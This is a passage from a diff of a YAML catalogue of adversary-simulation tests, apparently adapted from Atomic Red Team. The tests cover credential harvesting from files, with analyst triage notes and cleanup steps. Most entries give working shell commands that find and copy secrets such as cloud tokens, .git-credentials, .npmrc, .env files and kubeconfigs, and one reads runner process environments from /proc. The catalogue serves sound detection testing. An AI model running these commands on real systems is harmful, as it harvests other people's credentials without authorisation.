+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: msal_token_cache.json
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -path '*/.azure/#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .azure token caches followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: cd24a8ee-0800-48fb-a0bd-002e3bb79ed6
+    name: Google Cloud SDK credential databases collected
+    description: Searches the file system for Google Cloud SDK credential databases (~/.config/gcloud/credentials.db)
+      and copies their contents into one file, as attackers do to harvest secrets. Searching from / can take a while.
+      The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: aa12eb29-2dbb-414e-8b20-33d34af93543
+      art_name: Find GCP credentials
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: credentials.db
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -path '*/.config/gcloud/#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for gcloud credential databases followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 4cbe02d5-01e9-4b5e-bf3b-973426a18958
+    name: Oracle Cloud session tokens located
+    description: Searches for Oracle Cloud Infrastructure CLI session tokens (~/.oci/sessions/*/token) and prints
+      their paths.
+    source:
+      type: art
+      art_guid: 9d9c22c9-fa97-4008-a204-478cf68c40af
+      art_name: Find OCI credentials
+      changes: Searches every home directory (ART only ever looks in /.oci/sessions because it joins the search path
+        and .oci directly); permission errors no longer fail the test; paths are never stored.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+    execute:
+      shell: sh
+      command: |
+        find #{file_path} -path '*/.oci/sessions/*' -name "token" -type f 2>/dev/null || true
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs and prints the paths of any OCI session tokens.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: find for .oci session tokens.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 1002e6fc-14aa-4e8d-97a9-72e3829b626e
+    name: Travis CI configuration files collected
+    description: Searches the file system for Travis CI configuration files (.travis.yml), which can hold secrets
+      and copies their contents into one file, as attackers do to harvest secrets. Searching from / can take a while.
+      The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: 5312c7c3-775b-4437-a8b0-914b30cfebd4
+      art_name: Access Travis CI Config File
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: .travis.yml
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for CI configuration files followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: b34d6196-460f-4604-8e9d-8c73c77d2778
+    name: GitLab CI configuration files collected
+    description: Searches the file system for GitLab CI configuration files (.gitlab-ci.yml) and copies their contents
+      into one file, as attackers do to harvest secrets. Searching from / can take a while. The output contains any
+      secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: 98618067-a2c7-4d4b-9c89-403a90f43656
+      art_name: Access Gitlab CI Config File
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: .gitlab-ci.yml
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for CI configuration files followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 5b0f4e4b-2093-46c8-ad74-573ebd1e30f0
+    name: Terraform variable and state files collected
+    description: Searches the file system for Terraform variable and state files, which often hold cloud keys and
+      copies their contents into one file, as attackers do to harvest secrets. Searching from / can take a while.
+      The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: c3372ae9-b9bf-427a-b330-cb04fecb9c1d
+      art_name: Find Terraform credential files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filenames:
+        description: File names to look for, space-separated.
+        type: string
+        default: terraform.tfvars terraform.tfstate
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        for filename in #{filenames}; do find #{file_path} -name "$filename" -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null; done
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for terraform.tfstate or .tfvars followed by reads, outside CI runners.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 4145a70f-7667-4de3-b643-5973eb9b5d03
+    name: Docker registry credential files collected
+    description: Searches the file system for Docker client configs (~/.docker/config.json), which hold registry logins
+      and copies their contents into one file, as attackers do to harvest secrets. Searching from / can take a while.
+      The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: 5a668739-3a2f-4265-895f-c0e1e0b09eaa
+      art_name: Find Docker credentials
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: config.json
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -path '*/.docker/#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .docker/config.json followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 5b0681ba-1c2d-45a2-a669-d7fef00855b8
+    name: HashiCorp Vault token files collected
+    description: Searches the file system for HashiCorp Vault token files (.vault-token) and copies their contents
+      into one file, as attackers do to harvest secrets. Searching from / can take a while. The output contains any
+      secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: 2951c09f-b4f9-4248-ba75-6373709ebd55
+      art_name: Find HashiCorp Vault token files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: .vault-token
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .vault-token followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 4244ca65-f379-4699-94f3-9a7ea26f6bcc
+    name: Drone CI configuration files collected
+    description: Searches the file system for Drone CI configuration files (.drone.yml) and copies their contents
+      into one file, as attackers do to harvest secrets. Searching from / can take a while. The output contains any
+      secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: a11f22fb-a037-4cc2-bcfc-a133b287aa1b
+      art_name: Access Drone CI Config File
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: .drone.yml
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for CI configuration files followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: bb7e9bae-c33e-41b4-a902-fa23d1cc4024
+    name: GitHub Actions runner environment read from /proc
+    description: Reads the environment of GitHub Actions runner processes from /proc/<pid>/environ, where job secrets
+      and tokens can appear. Only meaningful on hosts running a self-hosted runner; skipped elsewhere. Output can
+      contain secrets, so it is never stored.
+    source:
+      type: art
+      art_guid: 51cde30c-0311-449a-8e15-542b59f95939
+      art_name: Dump GitHub Actions Runner Environment Variables from procfs
+      changes: Skipped when no runner process is running; output is never stored; success checks at least one runner
+        environment was read.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: pgrep -f 'Runner.Worker|Runner.Listener|runsvc|run.sh' >/dev/null 2>&1
+        shell: sh
+        description: A GitHub Actions runner process is running
+    execute:
+      shell: bash
+      command: |
+        found=0
+        for pid in $(pgrep -f 'Runner.Worker|Runner.Listener|runsvc|run.sh' 2>/dev/null); do tr '\0' '\n' < /proc/$pid/environ 2>/dev/null | grep -iE 'env|ssh' && found=1; done
+        [ "$found" = 1 ] || exit 1
+    sensitive_output: true
+    success_criteria: At least one runner process's environment is read.
+    cleanup:
+      shell: bash
+      command: 'true'
+    analyst_notes:
+      triage: Reads of /proc/*/environ for runner processes by other processes.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: d4014933-bd24-4ac5-b19a-478fa4cc1891
+    name: Git credential store files collected
+    description: Searches the file system for git credential store files (.git-credentials), which hold plain-text
+      tokens and copies their contents into one file, as attackers do to harvest secrets. Searching from / can take
+      a while. The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: c8367142-cbb0-47a4-96c7-ff9969fd64ea
+      art_name: Search for Git Credential Files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: .git-credentials
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .git-credentials followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 65403a4d-ed44-4f92-a1f2-2bcb0a2936f1
+    name: Application .env files collected
+    description: Searches the file system for application .env files in common application and home folders and copies
+      their contents into one file, as attackers do to harvest secrets. Searching from / can take a while. The output
+      contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: bcf8e58a-1cb7-4988-9227-3d3c70751811
+      art_name: Find .env Files Containing Application Credentials
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Folders to search, space-separated.
+        type: string
+        default: /home /Users /root /opt /srv /var/www /app /data /var/lib /tmp
+      filename:
+        description: File name pattern to look for.
+        type: string
+        default: .env*
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -maxdepth 6 -name "#{filename}" -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .env files across application folders followed by reads.
+      false_positives: Deployment and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 3e170dc5-4290-4cd3-a7e6-d49095882fb8
+    name: Database client credential files collected
+    description: Searches the file system for database client credential files (.pgpass, .my.cnf, .mongorc.js) and
+      copies their contents into one file, as attackers do to harvest secrets. Searching from / can take a while.
+      The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: e62bccc4-0200-47e9-b40a-4ea5328495b3
+      art_name: Find database credential files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filenames:
+        description: File names to look for, space-separated.
+        type: string
+        default: .pgpass .my.cnf .mongorc.js
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        for filename in #{filenames}; do find #{file_path} -name "$filename" -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null; done
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .pgpass or .my.cnf followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 23036b96-b0de-42d3-a589-f35d2d3f45cb
+    name: MySQL and Redis server configuration files collected
+    description: Searches the file system for MySQL and Redis server configuration files under /etc and copies their
+      contents into one file, as attackers do to harvest secrets. Searching from / can take a while. The output contains
+      any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: d1665562-c389-49fc-9cbe-92236816a105
+      art_name: Find system database configuration files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        for dir in /etc/mysql /etc/redis; do find "$dir" \( -name 'my.cnf' -o -name 'redis.conf' \) -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null; done
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: Reads of my.cnf or redis.conf by non-service accounts.
+      false_positives: Configuration management.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: eb976480-d485-4942-890b-8a398f6e1b3b
+    name: npm registry credential files collected
+    description: Searches the file system for npm configuration files (.npmrc), which hold registry tokens and copies
+      their contents into one file, as attackers do to harvest secrets. Searching from / can take a while. The output
+      contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: 2a24627b-061b-43e6-bece-a5b0638841dd
+      art_name: Find npm registry credential files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: .npmrc
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .npmrc followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: f3120e26-1c32-4ce9-9667-11d8452c3989
+    name: Jenkinsfiles collected
+    description: Searches the file system for Jenkins pipeline files (Jenkinsfile), which can hold secrets and copies
+      their contents into one file, as attackers do to harvest secrets. Searching from / can take a while. The output
+      contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: 18318786-e0c0-4bdf-979f-f022e6f5f2ef
+      art_name: Access Jenkinsfile
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+      filename:
+        description: File name to look for.
+        type: string
+        default: Jenkinsfile
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -name '#{filename}' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for Jenkinsfile followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: 0bc0e9ad-9eef-4ded-b547-e75a7d7e82ee
+    name: Kubernetes user kubeconfig files collected
+    description: Searches the file system for kubeconfig files (~/.kube/config), which hold cluster credentials and
+      copies their contents into one file, as attackers do to harvest secrets. Searching from / can take a while.
+      The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: 14575d1f-16b3-4a0b-8986-540e42e6a6cc
+      art_name: Find Kubernetes user configuration files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: Where to search.
+        type: path
+        default: /
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        find #{file_path} -path '*/.kube/config' -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null
+        [ -f "$OUT" ] || exit 1
+        cat "$OUT"
+      timeout_seconds: 1800
+    sensitive_output: true
+    success_criteria: The search runs; every matching file found is copied into the collection file.
+    cleanup:
+      shell: sh
+      command: rm -f "/tmp/simtest-creds.txt"
+      verify: '[ ! -e "/tmp/simtest-creds.txt" ]'
+    analyst_notes:
+      triage: find for .kube/config followed by reads.
+      false_positives: Backup, inventory and secret-scanning tools.
+    references:
+      - https://attack.mitre.org/techniques/T1552/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1552.001/T1552.001.yaml
+
+  - id: a5231eb6-4052-46ca-8c38-f9f184efcb51
+    name: Kubernetes cluster configuration files collected
+    description: Searches the file system for cluster kubeconfigs in /root/.kube and /etc/kubernetes, which can grant
+      cluster-admin and copies their contents into one file, as attackers do to harvest secrets. Searching from /
+      can take a while. The output contains any secrets found, so it is never stored.
+    source:
+      type: art
+      art_guid: af664fc0-0772-4866-a661-d49a22a13487
+      art_name: Find Kubernetes cluster configuration files
+      changes: Found files are copied into a collection file created readable only by its owner (umask 077; ART's
+        /tmp/creds.txt is usually readable by every local user); output is never stored; permission errors no longer
+        fail the test; cleanup is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        OUT="/tmp/simtest-creds.txt"
+        umask 077
+        : > "$OUT" || exit 1
+        for dir in /root /etc/kubernetes; do find "$dir" \( -path '*/.kube/config' -o -name '*.conf' \) -type f -exec sh -c 'echo "=== $1 ===" >> "$0"; cat "$1" >> "$0"' "$OUT" {} \; 2>/dev/null; done
